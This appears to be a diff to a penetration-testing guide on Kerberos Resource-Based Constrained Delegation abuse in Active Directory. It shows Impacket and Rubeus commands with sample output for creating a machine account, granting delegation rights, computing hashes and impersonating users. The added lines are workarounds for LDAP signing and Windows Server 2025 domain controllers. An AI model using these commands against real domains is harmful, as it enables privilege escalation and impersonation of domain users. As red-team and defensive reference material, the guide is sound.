@@ -13,17 +13,21 @@ tags : ["Techniques", "Active Directory"]
 
 Kerberos Resource-Based Constrained Delegation Attack (Kerberos RBCD / KRBCD). Resource-Based Constrained Delegation - Generic write abuse.
 
+You need an account with write access to `msDS-AllowedToActOnBehalfOfOtherIdentity` of the target computer, and the right to add a computer account to the domain.
+
 ## Installation
 
 ```plain
 git clone https://github.com/tothi/rbcd-attack
 ```
 
+The script needs [Impacket]({{< ref "tools/framework/impacket" >}}), which also has the `addcomputer.py` used below. The last steps use [Rubeus](https://github.com/GhostPack/Rubeus) on a Windows system.
+
 ### Abusing
 
 ### Create the computer object needed for the operation
 
-```plain
+```shell
 $ addcomputer.py -computer-name 'RECEPTION$' -computer-pass JteYeCym2JxkH -dc-ip 10.10.10.10 offsec.nl/jane:'Welkom123!'
 Impacket v0.9.22 - Copyright 2020 SecureAuth Corporation
 
@@ -32,7 +36,7 @@ Impacket v0.9.22 - Copyright 2020 SecureAuth Corporation
 
 ### Set rights for impersonation
 
-```plain
+```shell
 $ ./rbcd.py -f RECEPTION -t WIN10-TARGET -dc-ip 10.10.10.10 offsec.nl\\jane:'Welkom123!'
 Impacket v0.9.21 - Copyright 2020 SecureAuth Corporation
 
@@ -46,6 +50,8 @@ Impacket v0.9.21 - Copyright 2020 SecureAuth Corporation
 [*] Delegation rights modified succesfully!
 [*] RECEPTION$ can now impersonate users on WIN10-TARGET$ via S4U2Proxy
 ```
+
+This script fails if the Domain Controller enforces [LDAP signing](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing), even though it prints `LDAP bind OK`. In that case, use the `rbcd.py` that comes with Impacket with `-action write -use-ldaps`. See [Clean up](#clean-up) for the other options.
 
 ### Create RC4-HMAC hash for computer object
 
@@ -73,6 +79,8 @@ Z:\> .\Rubeus.exe hash /password:JteYeCym2JxkH /user:RECEPTION /domain:offsec.nl
 [*]       aes256_cts_hmac_sha1 : C4CB81B0428A8384445C981575393BADC6F468396B44D39F166754C5A896FD8A
 [*]       des_cbc_md5          : 528F4FE3A219FB6E
 ```
+
+Only the `rc4_hmac` hash is right here. The AES keys also depend on the user name, and for a computer account that name must end with `$`. Domain Controllers on [Windows Server 2025](https://learn.microsoft.com/en-us/windows-server/get-started/whats-new-windows-server-2025) do not issue RC4 TGTs. For those, use `/user:RECEPTION$` to calculate the hash, and `/aes256` instead of `/rc4` in the next step.
 
 ### Impersonate any user from the Active Directory
 
@@ -176,9 +184,9 @@ offsec.nl\JOHNDO-ADM
 
 ## Clean up
 
-Remove the delegation rights when you are done. The `rbcd.py` used above can only add them, the version that comes with Impacket can also remove them.
+Remove the delegation rights when you are done. The `rbcd.py` used above can only add them, the version that comes with Impacket can also remove them. Add `-use-ldaps` to both commands if the Domain Controller enforces LDAP signing.
 
-```plain
+```bash
 rbcd.py -delegate-from 'RECEPTION$' -delegate-to 'WIN10-TARGET$' -action remove -dc-ip 10.10.10.10 offsec.nl/jane:'Welkom123!'
 rbcd.py -delegate-to 'WIN10-TARGET$' -action read -dc-ip 10.10.10.10 offsec.nl/jane:'Welkom123!'
 ```
